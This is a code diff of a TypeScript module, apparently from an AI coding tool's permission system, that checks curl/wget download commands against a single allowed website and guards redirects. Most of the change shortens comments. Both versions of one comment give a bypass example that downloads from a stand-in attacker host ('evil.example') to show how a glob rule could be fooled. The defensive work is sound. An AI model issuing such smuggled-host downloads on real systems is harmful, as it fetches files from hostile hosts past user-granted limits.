@@ -1,36 +1,20 @@
-// "Downloads from <website> only": the narrow Always-allow choice for a curl/wget download
-// (Destin's review deck 2026-11-01, Q-6).
+// "Downloads from <website> only": the narrow Always-allow choice for a curl/wget download.
 //
-// WHY a separate rule kind (match: 'download-host') and not a glob pattern: a pattern such as
-// `curl*https://github.com/*` also matches `curl https://evil.example -o x https://github.com/y`,
-// because `*` crosses words. The website has to come from a PARSED address, so the engine asks
-// this module "what site does this download talk to?" at decision time and compares the answer
-// with the saved rule. The offer side (bash-grant-shapes) and the engine (subject-glob) both call
-// the one function below, so the sentence the card shows and the rule the engine honours cannot
-// disagree.
+// Its own rule kind (match: 'download-host'), not a glob: `curl*https://github.com/*` also matches
+// `curl https://evil.example -o x https://github.com/y`. The website comes from a PARSED address, by one function that
+// both the offer (bash-grant-shapes) and the engine (subject-glob) call.
 //
-// WHAT it is: a speed bump, not a sandbox. Claude Code's own docs warn that address-limited rules
-// are easy to get around (redirects, tricks in the address). So the module is an ALLOWLIST:
-//  * only a command made of options listed below and ONE plain http(s) address passes;
-//  * the address must match a strict spelling (letters, digits, dots, hyphens; no user:password@,
-//    no port, no backslash, no [] {} (curl expands those into many addresses), no IP numbers,
-//    no home-network names such as .local);
-//  * following redirects (curl -L, wget's default) is allowed ONLY because the engine runs such a command
-//    guarded (2026-11-02, review deck round 3 Q-7 "same-site"): every link hop must stay on the exact same
-//    website, and a hop to another website stops the download. The verdict marks these `followsRedirects`;
-//    the guard itself lives in main/harness/download-guard.ts. `--location-trusted` (sends passwords on to
-//    the other website) and an explicit --max-redirect=N stay refused;
-//  * anything else returns { ok: false } and the caller offers only the word-for-word choice.
-// Sending data out, config files, cookies from files, writing outside the project and variables
-// are already refused by riskyVariant (bash-risky-variants.ts) and are re-checked here.
+// A speed bump, not a sandbox, so it is an ALLOWLIST: only the options below with ONE strictly spelled http(s) address
+// pass. Following redirects is allowed only because the engine then runs the command guarded: every hop must stay on the
+// same website (main/harness/download-guard.ts). --location-trusted and --max-redirect=N are refused. Anything else
+// returns { ok: false } and only the word-for-word choice is offered. riskyVariant is re-checked here.
 import { riskyVariant } from './bash-risky-variants';
 import { spend } from './work-limit';
 
 export type DownloadHostVerdict =
   // url = the one address as typed; followsRedirects = the command would follow links (so it must run guarded).
   | { ok: true; program: 'curl' | 'wget'; host: string; url: string; followsRedirects: boolean }
-  // 'redirects' now means only: follows links in a way the guard cannot limit (--location-trusted, --max-redirect=N,
-  // or an output spelling the guard could not re-quote safely).
+  // 'redirects' = follows links in a way the guard cannot limit.
   | { ok: false; reason: 'redirects' | 'unclear' };
 
 const UNCLEAR: DownloadHostVerdict = { ok: false, reason: 'unclear' };
@@ -155,8 +139,7 @@ export function downloadHostVerdict(command: string): DownloadHostVerdict | null
   if (host === null) return UNCLEAR;
   // wget follows redirects unless told not to; curl only with -L / --location.
   const followsRedirects = program === 'wget' ? !maxRedirectZero : curlFollows;
-  // A following command is re-issued by the guard with every word re-quoted, so each word must be plain enough that
-  // quoting cannot change what it means (no ~ or * expansion, no spaces). Anything else stays word-for-word only.
+  // The guard re-issues a following command with every word re-quoted, so quoting must not be able to change any word.
   if (followsRedirects && !list.every((w) => w === address || SAFE_WORD.test(w))) return REDIRECTS;
   return { ok: true, program, host, url: address, followsRedirects };
 }
@@ -164,10 +147,9 @@ export function downloadHostVerdict(command: string): DownloadHostVerdict | null
 const SAFE_WORD = /^[A-Za-z0-9._\/=,+:-]+$/;
 const shq = (w: string) => `'${w.replace(/'/g, `'\\''`)}'`;
 
-/** The same download, rewritten so it can NOT follow a link: curl loses -L / --location, wget gains --max-redirect=0,
- *  and the address becomes `finalUrl` (where the guard already walked the same-website links to). Null = not a
- *  command the guard can re-issue. WHY the guard rewrites instead of watching: this way even if the website answers
- *  differently the second time, the command that actually runs has no way to reach another website. */
+/** The same download rewritten so it can NOT follow a link, with `finalUrl` (where the guard already walked the same-site
+ *  links) as the address; null if it cannot be re-issued. Rewriting, not watching: a second, different answer from the
+ *  site still cannot lead elsewhere. */
 export function sameSiteDownloadCommand(command: string, finalUrl: string): string | null {
   const v = downloadHostVerdict(command);
   if (!v || !v.ok || !v.followsRedirects || strictHostOf(finalUrl) !== v.host) return null;
